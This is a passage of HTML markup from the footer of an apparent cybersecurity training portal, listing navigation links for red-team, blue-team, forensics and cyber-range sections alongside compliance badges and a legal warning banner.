text-on-surface-variant max-w-sm">Premier cybersecurity portal, specialized multi-domain roadmaps, and next-generation interactive cyber range engineered for defensive specialists and tactical operators.</p><div class="flex flex-wrap gap-space-xs mt-space-xs"><span class="px-2.5 py-1 rounded bg-surface-container font-label-xs text-label-xs text-on-surface-variant tracking-wider">ISO/IEC 27001</span><span class="px-2.5 py-1 rounded bg-surface-container font-label-xs text-label-xs text-on-surface-variant tracking-wider">SOC 2 TYPE II</span><span class="px-2.5 py-1 rounded bg-surface-container font-label-xs text-label-xs text-on-surface-variant tracking-wider">NIST CSF 2.0</span><span class="px-2.5 py-1 rounded bg-surface-container font-label-xs text-label-xs text-on-surface-variant tracking-wider">MITRE ATT&amp;CK</span></div></div><div class="flex flex-col gap-space-sm"><span class="font-label-md text-label-md uppercase tracking-wider text-primary">Core Domains</span><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" data-path="red-team" href="#">Red Team Operations</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" data-path="blue-team" href="#">Blue Team &amp; SOC</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" data-path="dfir" href="#">DFIR &amp; Malware Lab</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" data-path="grc" href="#">GRC &amp; Risk Matrix</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" data-path="mind-map" href="#">Role Taxonomy Mind-Map</a></div><div class="flex flex-col gap-space-sm"><span class="font-label-md text-label-md uppercase tracking-wider text-primary">Tactical Infrastructure</span><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" data-path="cyber-range" href="#">Cyber Range Terminal</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" data-path="resource-vault" href="#">Tactical Resource Vault</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" data-path="cybersecurity-hub" href="#">Threat Intelligence Matrix</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" data-path="resource-vault" href="#">Zero-Day Intelligence Feed</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" data-path="mind-map" href="#">Certification Matrix</a></div><div class="flex flex-col gap-space-sm"><span class="font-label-md text-label-md uppercase tracking-wider text-primary">Tactical Grid &amp; Comms</span><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" href="#">Encrypted Matrix Channel</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" href="#">Operations Discord Grid</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" href="#">Security Bug Bounty</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" href="#">PGP Public Keyring</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" href="#">Advisory Mailing List</a></div></div><div class="w-full px-margin py-space-md bg-surface-container-lowest flex flex-col md:flex-row items-center justify-between gap-space-md text-on-surface-variant font-label-xs text-label-xs"><span class="font-code-md text-code-md text-outline">SHA256: 48e89f2a03cf68b1a8d05e26c6d09c2a6bf9973273e970a2eb2d4869bbd1f9dc</span><p class="text-center md:text-right font-body-sm text-body-sm text-outline">RESTRICTED ENVIRONMENT. ALL TELEMETRY LOGGED. UNAUTHORIZED BREACH ATTEMPTS ARE MITIGATED AND PROSECUTED UNDER COMPUTER FRAUD AND ABUSE ACT (CFAA).</p></div></footer></body></html>
